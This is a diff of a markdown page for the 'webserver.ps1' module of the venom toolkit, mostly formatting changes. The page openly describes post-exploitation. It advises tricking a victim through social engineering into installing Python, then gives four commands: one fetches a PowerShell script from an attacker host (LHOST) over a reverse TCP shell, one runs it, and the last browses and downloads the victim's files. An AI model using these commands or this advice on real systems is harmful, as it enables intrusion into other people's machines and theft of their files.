@@ -17,7 +17,7 @@
    conversation **`@europol123`** have ask me how do i download files from compromissed machine using shell access ?<br /><br />
    **My response:** Use python http.server executed on target machine to build an webserver, and then access it on<br />
    attacker web browser to be abble to read/download/browse directorys. **<= REMARK:** http.server its limmited to<br />
-   what he can do derivated to directory ACL permissions (F)(R)(W) attributes ..<br /><br />
+   what he can do derivated to remote directorys ACL permissions (F)(R)(W) attributes ..<br /><br />
    **His response:** And if target machine does not have python (http.server) installed ??<br /><br />
    **My response:** Use Social Engineering technic to trick target user into installing python..<br />
    And thats the main reason why **[`webserver.ps1`](https://github.com/r00t-3xp10it/venom/blob/master/aux/webserver.ps1)** have born ...
@@ -34,14 +34,14 @@
    The follow 4 steps describes how to use webserver.ps1 on venom reverse tcp shell's<br /><br />
 
    1º - Place this cmdlet in attacker machine apache2 webroot<br />
-        execute: cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1<br /><br />
+        **execute:** `cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1`<br /><br />
 
    2º - Then upload the webserver using the reverse tcp shell prompt (handler)<br />
-        execute: cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1<br /><br />
+        **execute:** `cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1`<br /><br />
 
    3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
-        execute: powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16<br /><br />
+        **execute:** `powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16`<br /><br />
 
-   4º - In attacker PC access 'http://RHOST/8086/' (web browser) to read/browse/download files.<br />
+   4º - In attacker PC access **`'http://RHOST/8086/'`** (web browser) to read/browse/download files.<br />
 
 <br />
